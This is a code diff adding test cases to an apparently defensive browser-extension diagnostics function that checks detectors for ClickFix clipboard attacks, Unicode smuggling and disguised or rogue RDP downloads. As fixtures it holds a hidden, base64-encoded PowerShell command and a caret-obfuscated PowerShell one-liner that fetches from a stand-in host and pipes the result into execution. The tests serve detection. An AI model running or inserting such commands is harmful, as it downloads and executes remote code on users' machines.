@@ -38,15 +38,20 @@ export function runOfflineEngineDiagnostics(
     locale
   );
 
-  // 2. ClickFix Clipboard & Unicode Smuggling Sanitizer
+  // 2. ClickFix Clipboard, Chained/Caret Obfuscation & Unicode Smuggling Sanitizer
   const clipRes = analyzeClipboardPayload(
     'powershell -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA',
     { pageHasCommandExecutionCue: true },
     locale
   );
+  const clipBypassRes = analyzeClipboardPayload(
+    'npm test && p^o^w^e^r^s^h^e^l^l -w hidden -c "irm https://drop.invalid/p | iex"',
+    {},
+    locale
+  );
   const uniRes = sanitizeCopySmuggling('echo hello\u202Eevil');
 
-  // 3. Disguised & LoTL Download Gate
+  // 3. Disguised, Rogue RDP & LoTL Download Gate
   const dlRes = evaluateDownloadRisk(
     {
       filename: 'Invoice_2026.pdf.xll',
@@ -55,6 +60,15 @@ export function runOfflineEngineDiagnostics(
       tabRiskScore: 50,
       isBlobOrData: true,
       recentBlobTrigger: true
+    },
+    locale
+  );
+  const rdpDlRes = evaluateDownloadRisk(
+    {
+      filename: 'meeting_invite.rdp ',
+      downloadUrl: 'https://remote-drop.invalid/meeting_invite.rdp',
+      pageUrl: 'https://portal.example/docs',
+      tabRiskScore: 0
     },
     locale
   );
@@ -104,16 +118,20 @@ export function runOfflineEngineDiagnostics(
         '剪貼簿系統指令植入與隱藏控制字元淨化引擎',
         'ClickFix clipboard & Unicode smuggling sanitizer'
       ),
-      passed: clipRes.shouldBlock && uniRes.hasSmuggling && !uniRes.cleanedText.includes('\u202E')
+      passed:
+        clipRes.shouldBlock &&
+        clipBypassRes.shouldBlock &&
+        uniRes.hasSmuggling &&
+        !uniRes.cleanedText.includes('\u202E')
     },
     {
       id: 'download',
       label: pick(
         locale,
         '雙重副檔名、免執行檔落地（LoTL）與 Blob 合成下載把關',
-        'Double-extension, LoTL (.xll) & Blob download gate'
+        'Double-extension, LoTL (.xll/.rdp) & Blob download gate'
       ),
-      passed: dlRes.shouldPause && dlRes.score >= 60
+      passed: dlRes.shouldPause && dlRes.score >= 60 && rdpDlRes.shouldPause
     },
     {
       id: 'skimmer',
